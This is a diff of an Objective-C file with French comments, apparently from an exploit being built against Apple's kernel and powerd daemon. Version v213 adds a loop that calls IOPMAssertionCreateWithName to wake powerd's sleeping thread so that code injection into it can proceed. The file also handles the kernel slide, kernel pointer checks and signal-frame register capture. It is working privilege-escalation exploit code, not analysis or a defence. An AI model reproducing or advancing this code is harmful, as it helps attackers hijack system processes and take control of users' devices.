@@ -23,6 +23,7 @@
 #import <sys/stat.h>
 #import <crt_externs.h>
 #import <notify.h>
+#import <IOKit/pwr_mgt/IOPMLib.h>
 
 // v178 : capture des 29 registres du cadre de signal, sans rien restaurer.
 static volatile uint64_t v178Regs[29];
@@ -1939,7 +1940,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v212 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v213 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2015,7 +2016,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v212): arret au premier fil eligible, arguments au bon offset =====
+        // ===== S39 (v213): reveil de powerd par IOPMAssertionCreateWithName ===== 
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2130,6 +2131,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         // l'armement : S39_REJET neon=0 sp=0, puis S39_NO_THREAD.  On revient
         // donc a l'arret au premier fil eligible, et les arguments ne sont lus
         // que pour le fil retenu, au bon offset.
+        //
+        // v213 : v212 a montre que les notifications n'atteignent pas le fil de
+        // powerd — 25 postes en 60 s, aucune livraison, et 400 s d'attente n'y
+        // changent rien.  Le fil dort dans kevent64 et ne se reveille que sur un
+        // evenement de sa kqueue.  IOPMAssertionCreateWithName envoie un vrai
+        // message a powerd : on l'appelle a chaque tour de la boucle.
         {
             int (^wF2B)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
                 for (int i = 0; i < 6; i++) {
@@ -2577,6 +2584,21 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 int nextPoll = 0;
                 while (canInject &&
                        CFAbsoluteTimeGetCurrent() - tWake < 60.0) {
+                    // v213 : un VRAI message vers powerd.  Les notifications
+                    // n'atteignent pas son fil (v212 : 25 postes, 0 livraison,
+                    // et 400 s d'attente n'y changent rien) ; il dort dans
+                    // kevent64 et ne se reveille que sur un evenement de sa
+                    // kqueue.  IOPMAssertionCreateWithName lui en envoie un.
+                    {
+                        IOPMAssertionID aid = 0;
+                        IOReturn ar = IOPMAssertionCreateWithName(
+                            kIOPMAssertionTypeNoIdleSleep,
+                            kIOPMAssertionLevelOn,
+                            CFSTR("terminus"), &aid);
+                        if (ar == kIOReturnSuccess) {
+                            IOPMAssertionRelease(aid);
+                        }
+                    }
                     notify_post(wakeNames[wakeIndex++ % wakeCount]);
                     wakePosts++;
                     usleep(200000);
